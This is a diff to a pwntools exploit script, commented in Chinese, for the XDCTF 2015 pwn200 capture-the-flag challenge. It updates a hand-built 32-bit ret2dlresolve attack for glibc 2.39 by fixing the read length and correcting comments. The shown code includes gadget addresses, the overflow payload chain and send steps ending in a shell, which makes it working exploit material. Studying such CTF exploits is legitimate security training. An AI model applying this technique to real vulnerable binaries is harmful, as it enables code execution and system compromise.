@@ -5,8 +5,8 @@ ret2dlresolve（手工构造版）—— XDCTF 2015 pwn200 / 32 位 / Partial RE
 
 赛题条件：
     32 位动态链接、Partial RELRO（.dynamic/.got 可写）、NX、无 Canary、无 PIE；
-    只导入了 setbuf / read / strlen / __libc_start_main，没有 system、没有 "/bin/sh"，
-    也没有 write/puts，无法泄露 libc 地址。
+    导入了 setbuf / read / strlen / write / __libc_start_main，但没有 system 与 "/bin/sh"。
+    本题故意不借助 write 泄露 libc，而是演示不依赖目标 libc 版本的单阶段 ret2dlresolve。
 
 机制：
     .plt[0] 会把 reloc_index 压栈并跳到 _dl_runtime_resolve，
@@ -15,8 +15,8 @@ ret2dlresolve（手工构造版）—— XDCTF 2015 pwn200 / 32 位 / Partial RE
     三张表都可读，于是把“伪造项”写进可写的 .bss，让索引都指向伪造项，
     即可让解析器把 "system" 解析出来。
 
-现代 glibc（>= 2.34）的两个坑（本题踩坑实录）：
-    1) _dl_fixup 会读 versym[sym_index]（.gnu.version 表）做版本检查。
+Ubuntu 24.04 / glibc 2.39 下的两个坑（本题踩坑实录）：
+    1) _dl_fixup 会读 DT_VERSYM 指向的 versym[sym_index] 做版本检查。
        伪造的 sym_index 很大，会越界读到随机内存并解引用 l_versions[ndx] 而崩溃。
        解决：挑选 sym_index，使 versym 数组越界读取的位置落在只读段之后的
        零填充页（值 0 -> ndx=0 -> l_versions[0].hash==0 -> version=NULL）。
@@ -24,7 +24,7 @@ ret2dlresolve（手工构造版）—— XDCTF 2015 pwn200 / 32 位 / Partial RE
        需要先用 pop4 类 gadget 把 read 的三个参数弹掉，再 ret 到 plt0。
 
 Payload：
-    padding(112) + read@plt + pop4;ret + 0 + WORK + 0xA00 + 0
+    padding(112) + read@plt + pop4;ret + 0 + WORK + 0xB00 + 0
                  + plt0 + reloc_index + fake_ret + "/bin/sh"
 
 运行前提：python3 + pwntools；32 位运行库。
@@ -47,7 +47,7 @@ context.log_level = os.environ.get("LOG", "info")
 OFFSET = 112
 POP4 = 0x08048648          # pop ebx; pop esi; pop edi; pop ebp; ret
 WORK = 0x0804A100          # 可写页中的一个空白区域
-BLOB_LEN = 0xB00           # 必须覆盖到 fake_sym(0x804aa6c)；且字节中不能含 0x0a（gets 会截断）
+BLOB_LEN = 0xB00           # 必须覆盖到 fake_sym(0x804aa6c)，由 read(0, WORK, BLOB_LEN) 读入
 
 
 def start():
@@ -128,7 +128,7 @@ def main():
 
     payload = flat(
         b"A" * OFFSET,
-        read_plt,     # 先 read(0, WORK, 0xA00)，把伪造结构写进 .bss
+        read_plt,     # 先 read(0, WORK, 0xB00)，把伪造结构写进 .bss
         POP4,         # 用 pop4 弹掉 read 的三个参数，使栈顶正好是 reloc_index
         0, WORK, BLOB_LEN, 0,
         plt0,         # 进入 .plt[0] -> _dl_runtime_resolve
@@ -142,7 +142,7 @@ def main():
     io.recvuntil(b"Welcome to XDCTF2015~!")
     io.recvline()
     io.sendline(payload)
-    time.sleep(0.3)        # 等 gets 读完第一行，别让伪造表被 stdio 缓冲区吞掉
+    time.sleep(0.3)        # 等第一轮 read(0, buf, 256) 返回后再发送第二段伪造表
     io.send(bytes(blob))
     get_shell(io)
 
